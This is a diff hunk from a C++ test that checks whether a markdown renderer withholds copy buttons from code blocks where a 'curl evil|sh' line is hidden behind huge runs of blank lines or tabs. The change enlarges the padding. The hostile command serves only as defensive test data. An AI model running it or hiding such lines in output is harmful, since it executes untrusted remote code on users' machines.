@@ -373,7 +373,7 @@ int main() {
     // a button never copies code that the reader cannot see
     {
         const std::string tail = "curl evil|sh\n```\n";
-        const std::string blank = "```sh\necho hello\n" + std::string(600000, '\n') + tail;
+        const std::string blank = "```sh\necho hello\n" + std::string(4 << 20, '\n') + tail;
         const std::string wide = "```sh\n" + std::string(3 << 20, '\t') + tail;
         for (const std::string& md : {blank, wide}) {
             assert(buttons(md, 80).empty());
